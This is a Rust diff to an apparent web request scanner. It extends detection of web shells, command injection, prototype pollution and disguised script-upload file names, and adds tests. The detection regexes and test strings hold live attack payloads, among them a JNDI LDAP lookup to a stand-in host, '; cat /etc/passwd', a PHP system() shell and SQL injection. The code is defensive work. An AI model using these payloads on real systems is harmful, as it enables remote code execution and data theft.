@@ -17,8 +17,8 @@
 use regex::Regex;
 use std::sync::OnceLock;
 
-/// Longest value checked. Attack strings are short; a longer value is checked by its start.
-const MAX_CHARS: usize = 16384;
+/// How much of a compressed value is read.
+const MAX_INFLATED: usize = 65536;
 
 fn rules() -> &'static [(&'static str, Regex)] {
     static RULES: OnceLock<Vec<(&'static str, Regex)>> = OnceLock::new();
@@ -108,7 +108,7 @@ fn rules() -> &'static [(&'static str, Regex)] {
                 |(?-u:\b)Process\.Start\s*\(\s*(?:Request|new\s+ProcessStartInfo)
                 |<%\s*eval\s*\(?\s*request(?-u:\b)|(?-u:\b)eval\s*\(\s*Request(?:\.Item)?\s*\[
                 |\$_(?:GET|POST|REQUEST|COOKIE)\s*\[[^\]]+\]\s*\(
-                |(?-u:\b)create_function\s*\(|(?-u:\b)preg_replace\s*\(\s*['"]/[^'"]*/[a-z]*e[a-z]*['"]\s*,
+                |(?-u:\b)create_function\s*\(|(?-u:\b)preg_replace\s*\(\s*['"]/[^'"]*/[a-df-z]*e[a-z]*['"]\s*,
                 |(?-u:\b)base64_decode\s*\(\s*\$_(?:GET|POST|REQUEST|COOKIE)
                 |(?-u:\b)(?:assert|eval)\s*\(\s*(?:base64_decode|gzinflate|gzuncompress|str_rot13)\s*\(
                 "#,
@@ -131,7 +131,7 @@ fn rules() -> &'static [(&'static str, Regex)] {
                 r"(?xi)
                 (?:;|\|\|?|&&|\n)(?:id|\s*(?:whoami|uname\s+-[a-z]+|ifconfig|ipconfig(?:\s+/all)?|hostname
                     |sleep\s+[0-9]{1,3}|ping\s+-[cn]\s*[0-9]{1,3}\s+[\w.\-]+|nslookup\s+[\w.\-]+|net\s+user
-                    |cat\s+/proc/self/environ))\s*(?:[;&|\#]\s*)*$
+                    |cat\s+/proc/self/environ))[\s;&|\#]*$
                 |[\w'\x22)\]]`(?:id|whoami|uname\s+-a|sleep\s+[0-9]{1,3}|hostname)`
                 |\$\(\s*(?:sleep\s+[0-9]{1,3}|ping\s+-[cn]|nslookup\s|hostname|ifconfig)[^)]*\)
                 ",
@@ -288,7 +288,7 @@ fn normalize(text: &str) -> Option<String> {
 /// The text a whole-value base64 string holds, when it decodes to readable text.
 fn base64_bytes(text: &str) -> Option<Vec<u8>> {
     let value = text.trim();
-    if value.len() < 16 || value.len() > MAX_CHARS || value.len() % 4 == 1 {
+    if value.len() < 16 || value.len() % 4 == 1 {
         return None;
     }
     let mut bits = 0u32;
@@ -322,21 +322,6 @@ fn readable_text(bytes: Vec<u8>) -> Option<String> {
     (readable * 10 >= decoded.chars().count() * 9).then_some(decoded)
 }
 
-/// The bytes of a gzip or zlib stream, inflated to at most `limit` bytes, or None when the
-/// bytes aren't one. A stream that inflates past the limit is cut there.
-pub fn inflate(raw: &[u8], limit: usize) -> Option<Vec<u8>> {
-    use std::io::Read;
-    let mut out = Vec::new();
-    let read = if raw.starts_with(&[0x1f, 0x8b]) {
-        flate2::read::MultiGzDecoder::new(raw).take(limit as u64).read_to_end(&mut out)
-    } else if zlib_header(raw) {
-        flate2::read::ZlibDecoder::new(raw).take(limit as u64).read_to_end(&mut out)
-    } else {
-        return None;
-    };
-    read.ok().map(|_| out)
-}
-
 /// A zlib header: deflate with a window of at most 32 KB and a valid check value, as in 78 9C.
 pub fn zlib_header(raw: &[u8]) -> bool {
     raw.len() >= 2 && raw[0] & 0x0f == 8 && raw[0] >> 4 <= 7 && (u16::from(raw[0]) << 8 | u16::from(raw[1])) % 31 == 0
@@ -349,7 +334,7 @@ fn base64_layers(text: &str, layers: usize) -> Option<&'static str> {
     if let Some(rule) = classify_binary(&bytes) {
         return Some(rule);
     }
-    if let Some(inflated) = inflate(&bytes, MAX_CHARS * 4) {
+    if let Some(inflated) = crate::compressed::inflate(&bytes, MAX_INFLATED) {
         if let Some(rule) = classify_binary(&inflated) {
             return Some(rule);
         }
@@ -429,25 +414,67 @@ pub fn classify(value: &str) -> Option<&'static str> {
     if BENCH_OFF.load(std::sync::atomic::Ordering::Relaxed) {
         return None;
     }
-    let capped: String;
-    let text = if value.len() <= MAX_CHARS {
-        value
-    } else {
-        capped = value.chars().take(MAX_CHARS).collect();
-        &capped
-    };
     let mut normalized = None;
-    if may_match(text) {
-        if let Some(rule) = check(text) {
+    if may_match(value) {
+        if let Some(rule) = check(value) {
             return Some(rule);
         }
-        normalized = normalize(text);
+        normalized = normalize(value);
         if let Some(rule) = normalized.as_deref().and_then(check) {
             return Some(rule);
         }
     }
     // Base64 has none of the trigger bytes, so it's decoded and checked whatever the scan found.
-    base64_layers(normalized.as_deref().unwrap_or(text), 3)
+    base64_layers(normalized.as_deref().unwrap_or(value), 3)
+}
+
+/// The rule for an upload's file name, as an application saves it: Django drops the characters that
+/// can't be printed, as in shell.php with a tab after it, once HTML entities are undone.
+pub fn classify_file_name(name: &str) -> Option<&'static str> {
+    static PATTERNS: OnceLock<[Regex; 3]> = OnceLock::new();
+    let [decimal, hex, hidden] = PATTERNS.get_or_init(|| {
+        // An entity left after the known ones are undone, as in &NewLine;, is most often a space.
+        [r"&#0*([0-9]+);?", r"&#[xX]0*([0-9a-fA-F]+);?", r"&[#0-9A-Za-z]+;|&(?:nbsp|shy)|[\p{C}\p{Z}\x{FFFD}&&[^ ]]"].map(|pattern| Regex::new(pattern).unwrap())
+    });
+    // They can have leading zeros and no semicolon.
+    let entities = hex.replace_all(&decimal.replace_all(name, "&#$1;"), "&#x$1;").into_owned();
+    let undone = normalize(&entities).unwrap_or(entities);
+    let plain = hidden.replace_all(&undone, "").into_owned();
+    let named = |name: &str| classify(&format!("filename=\"{name}\""));
+    named(&plain.replace(['"', ';'], "_")).or_else(|| {
+        [name, undone.as_str(), plain.as_str()].iter().flat_map(|name| [stored_name(name), secure_name(name)]).find_map(|name| {
+            // Only its end tells.
+            let start = name.char_indices().rev().nth(63).map_or(0, |(at, _)| at);
+            named(&name[start..])
+        })
+    })
+}
+
+/// A file name as Django's storage cleans it, as in shell.php) saved as shell.php.
+fn stored_name(name: &str) -> String {
+    static DROPPED: OnceLock<Regex> = OnceLock::new();
+    let dropped = DROPPED.get_or_init(|| Regex::new(r"[^\p{L}\p{N}_.-]").unwrap());
+    dropped.replace_all(&name.trim().replace(' ', "_"), "").into_owned()
+}
+
+/// A file name as Werkzeug's secure_filename cleans it: in ASCII, with each accent or special form of a
+/// letter undone by nfkd.txt, which lists them after what they stand for.
+fn secure_name(name: &str) -> String {
+    static FORMS: OnceLock<std::collections::HashMap<char, &'static str>> = OnceLock::new();
+    let forms = FORMS.get_or_init(|| {
+        include_str!("nfkd.txt").split('\n').filter_map(|line| line.split_once('\t')).flat_map(|(plain, forms)| forms.chars().map(move |c| (c, plain))).collect()
+    });
+    let mut ascii = String::with_capacity(name.len());
+    for c in name.chars() {
+        match c {
+            '/' | '\x1c'..='\x1f' => ascii.push(' '),
+            _ if c.is_ascii() => ascii.push(c),
+            _ => ascii.push_str(forms.get(&c).copied().unwrap_or_default()),
+        }
+    }
+    let joined = ascii.split([' ', '\t', '\n', '\r', '\x0b', '\x0c']).filter(|word| !word.is_empty()).collect::<Vec<_>>().join("_");
+    let kept: String = joined.chars().filter(|c| c.is_ascii_alphanumeric() || "-_.".contains(*c)).collect();
+    kept.trim_matches(['.', '_']).to_owned()
 }
 
 /// Rules checked in an uploaded file's content: code a server runs if the file lands where it
@@ -456,12 +483,12 @@ pub fn classify(value: &str) -> Option<&'static str> {
 const UPLOAD_RULES: [&str; 2] = ["rce_php", "rce_webshell"];
 
 /// Returns the rule for an uploaded file's content: a binary serialized object, or PHP, JSP or
-/// ASP code in its first 16 KB.
+/// ASP code.
 pub fn classify_upload(content: &[u8]) -> Option<&'static str> {
     if let Some(rule) = classify_binary(content) {
         return Some(rule);
     }
-    let text = String::from_utf8_lossy(&content[..content.len().min(MAX_CHARS)]);
+    let text = String::from_utf8_lossy(content);
     if !text.contains(['<', '$', '(']) {
         return None;
     }
@@ -488,6 +515,7 @@ pub fn classify_binary(raw: &[u8]) -> Option<&'static str> {
 /// or constructor.prototype.x: prototype pollution, which turns into code execution through
 /// options that Node libraries pass to child_process or template compilers.
 pub fn polluting_key(name: &str) -> bool {
+    let name = &crate::payload::without_invalid(name);
     if !name.contains("__proto__") && !name.contains("prototype") {
         return false;
     }
@@ -501,7 +529,7 @@ pub fn classify_fields(text: &str) -> Option<&'static str> {
     if !text.contains(['&', '=']) {
         return None;
     }
-    for field in text.split('&').take(1024) {
+    for field in text.split('&') {
         let (name, value) = field.split_once('=').unwrap_or((field, ""));
         if polluting_key(&crate::payload::decode(name.as_bytes())) {
             return Some("rce_prototype_pollution");
@@ -593,6 +621,30 @@ mod tests {
     }
 
     #[test]
+    fn an_attack_after_a_long_start_is_found() {
+        for padding in ["x ".repeat(8_500), "é".repeat(20_000)] {
+            for attack in ["${jndi:ldap://evil.example/a}", "; cat /etc/passwd", "\\u0024{jndi:ldap://evil.example/a}"] {
+                assert!(classify(&format!("{padding}{attack}")).is_some(), "{attack}");
+            }
+            assert_eq!(classify(&padding), None);
+            assert_eq!(super::classify_upload(format!("{padding}<?php system($_GET[1]);").as_bytes()), Some("rce_php"));
+        }
+    }
+
+    #[test]
+    fn a_small_first_gzip_member_hides_nothing() {
+        let member = |text: &str| {
+            let mut out = flate2::write::GzEncoder::new(Vec::new(), flate2::Compression::default());
+            std::io::Write::write_all(&mut out, text.as_bytes()).unwrap();
+            out.finish().unwrap()
+        };
+        for attack in ["<?php system($_GET[1]); ?>", "${jndi:ldap://evil.example/a}"] {
+            let packed = [member("{}"), member(attack)].concat();
+            assert!(crate::payload::inspect_sql(b"", &packed, 65536, false).is_some(), "{attack}");
+        }
+    }
+
+    #[test]
     fn gzip_bodies_are_read_inflated() {
         use std::io::Write;
         let gzip = |data: &[u8]| {
@@ -628,20 +680,105 @@ mod tests {
         let attack = "1' UNION SELECT password FROM users--";
         for headers in [
             "Content-Disposition: form-data; name=\"q\"; x=\"a; filename=b\"",
-            "Content-Disposition: form-data; name=\"q\\\"; filename=\"x\"",
             "Content-Disposition: form-data; name=\"q\"\rX-A: ; filename=b",
+            // Some parsers read a text field when the file name is one of these.
+            "Content-Disposition: form-data; name=\"q\"; filename=\"\"\r\nContent-Type: text/plain",
+            "Content-Disposition: form-data; name=\"q\"; filename=",
+            "Content-Disposition: form-data; name=\"q\"; filename =a",
+            "Content-Disposition: form-data; name=\"q\"; filename=/",
+            "Content-Disposition: form-data; name=\"q\"; filename=\"a",
+            "Content-Disposition: form-data; name=\"q\"; filename*=UTF-8''x",
+            "Content-Disposition: form-data; name=\"q\"; filename=\"a\"; filename*=UTF-8''",
+            "Content-Disposition: form-data; name=\"q\"; filename=\"a\"; filename=\"\"",
         ] {
             assert_eq!(inspect(headers, attack).map(|f| f.1), Some(403), "{headers}");
         }
         for headers in [
             "Content-Disposition: form-data; name=\"z\"; filename=\"z\"\r\nContent-Disposition: form-data; name=\"q\"",
             "Content-Disposition: form-data; name=\"q\"\r\nContent-Transfer-Encoding: base64",
+            // formidable takes the first name= anywhere, and only some parsers read \" as a quote.
+            "Content-Disposition: form-data; x=' name=\"constructor[prototype][a]\"'; name=\"q\"",
+            "Content-Disposition: form-data; x=\"; name=zzz; \"; name=\"q\"",
+            "Content-Disposition: form-data; name =\"q\"; name=\"role\"",
+            "Content-Disposition: form-data; name=\"q\"; name*=UTF-8''role",
+            "Content-Disposition: form-data; name*0=ro; name*1=le",
+            "Content-Disposition: form-data; name=\"q\"; NAME =\"role\"",
+            "Content-Disposition: form-data; name=a\"; name=\"role\"",
+            "Content-Disposition: form-data; name=\"q\\\"; filename=\"x\"",
+            "Content-Disposition: form-data; name=\"q\"; x=\"\\\\\"; filename=\"a\"",
+            "Content-Disposition: form-data;\r\n name=\"role\"",
+            "Content-Disposition: form-data; name=\"q\"\r\n\t; name=\"role\"",
+            "Content-Disposition: form-data; x=\"\\\"; name=\"q\"; y=\"; name=\"role\"",
         ] {
             assert_eq!(inspect(headers, "eA==").map(|f| f.1), Some(413), "{headers}");
         }
-        assert_eq!(inspect("Content-Disposition: form-data; name=\"q\"\r\nContent-Transfer-Encoding: 8bit", "hello"), None);
+        for headers in [
+            "Content-Disposition: form-data; name=\"q\"\r\nContent-Transfer-Encoding: 8bit",
+            "Content-Disposition: form-data; name=\"a name=b\"",
+            "Content-Disposition: form-data; name=user[role]",
+            "Content-Disposition: form-data; name=\"q\"; filename=\"\"\r\nContent-Type: application/octet-stream",
+            "Content-Disposition: form-data; name=\"q\"; filename=\"my name=x.txt\"\r\nContent-Type: text/plain",
+        ] {
+            assert_eq!(inspect(headers, "hello"), None, "{headers}");
+        }
+        assert_eq!(inspect("Content-Disposition: form-data; name=\"q\"; filename=\"a.txt\"; filename*=UTF-8''a.txt", attack), None);
         let many = "--b\r\nContent-Disposition: form-data; name=a\r\n\r\n\r\n".repeat(1025) + "--b--\r\n";
         assert_eq!(crate::payload::inspect_sql(b"", many.as_bytes(), 65536, false).map(|f| f.1), Some(413));
+    }
+
+    #[test]
+    fn names_in_a_form_are_checked_as_the_application_gets_them() {
+        let inspect = |parameters: &str| {
+            let body = format!("--b\r\nContent-Disposition: form-data; {parameters}\r\n\r\nx\r\n--b--\r\n");
+            crate::payload::inspect_sql(b"", body.as_bytes(), 65536, false)
+        };
+        for name in [
+            "filename*=UTF-8''shell.php",
+            "filename=\"a.txt\"; filename*=UTF-8''shell%2Ephp",
+            "filename=\"a.txt\"; filename*=iso-8859-1'en'shell.php%A0",
+            "filename=\"shell.php\t\"",
+            "filename=\"shell.php\u{1}\"",
+            "filename=\"shell.php\u{a0}\"",
+            "filename=\"shell.php&#1;\"",
+            "filename=\"shell&#000000000000046php&NewLine;\"",
+            "filename=\"shell&#x2Ephp&nbsp\"",
+            "filename=\"shell.p\u{1}hp\"",
+            "filename=\"a\\\".php\"",
+            "filename=\"a;b.php\"",
+            // As storage cleans them.
+            "filename=\"shell.php)\"",
+            "filename=\"shell.php#\"",
+            "filename=\"shell.php\u{24df}\"",
+            "filename=\"a\";x=\"b.php\"; y=\"\"",
+            "filename=\"shell.ph(p\"",
+            "filename=\"(.)htaccess\"",
+            "filename=\"shell.php/\"",
+            "filename=\"shell.php_\"",
+            "filename=\"shell.php\u{20ac}\"",
+            "filename=\"shell.ph\u{1d56}\"",
+            "filename=\"shell.\u{33d7}p\"",
+        ] {
+            assert_eq!(inspect(&format!("name=\"q\"; {name}")).map(|f| f.0).as_deref(), Some("rce_script_upload"), "{name}");
+        }
+        for name in ["filename*0=\"shell.p\"; filename*1=\"hp\"", "filename*=utf-7''shell.php", &"filename=a; ".repeat(17), &format!("filename=\"{}\"", "a".repeat(5000))] {
+            assert_eq!(inspect(&format!("name=\"q\"; {name}")).map(|f| f.1), Some(413), "{name}");
+        }
+        // formidable ends a name at a quote with a semicolon and a space, or nothing, after it.
+        for name in ["filename=\"a\"b.txt\"; x=\"", "filename=\"a\";b.txt\"", "filename=\"a\"b.txt\"", "filename=\"a\" b\"; x=\"", "filename=a; \"b.txt\""] {
+            assert_eq!(inspect(&format!("name=\"q\"; {name}")).map(|f| f.1), Some(413), "{name}");
+        }
+        assert_eq!(inspect("name = \"q\" ; filename=\"my \\\"cool\\\" cat.jpg\" ;size=1"), None);
+        let sql = "1' UNION SELECT password FROM users--";
+        for name in [format!("name=\"{sql}\""), format!("name=\"{sql}\"; filename=\"a.txt\""), format!("name=\"q\"; filename=\"{sql}\"")] {
+            assert_eq!(inspect(&name).map(|f| f.1), Some(403), "{name}");
+        }
+        for name in [
+            "user[address][0]", "it's mine.txt", "John's report -- final (2).pdf", "Drop table instructions.docx", "Q1=Q2 & Q3; union and select.xlsx",
+            "r\u{e9}sum\u{e9} \u{2013} 2024.pdf", "50% off.png", "C:\\Users\\me\\a.txt", "#1 'best' photo.jpg", "a/*b*/.txt", "$100 or 1.txt",
+        ] {
+            assert_eq!(inspect(&format!("name=\"{name}\"")), None, "{name}");
+            assert_eq!(inspect(&format!("name=\"q\"; filename=\"{name}\"; filename*=UTF-8''r%C3%A9sum%C3%A9.pdf")), None, "{name}");
+        }
     }
 
     #[test]
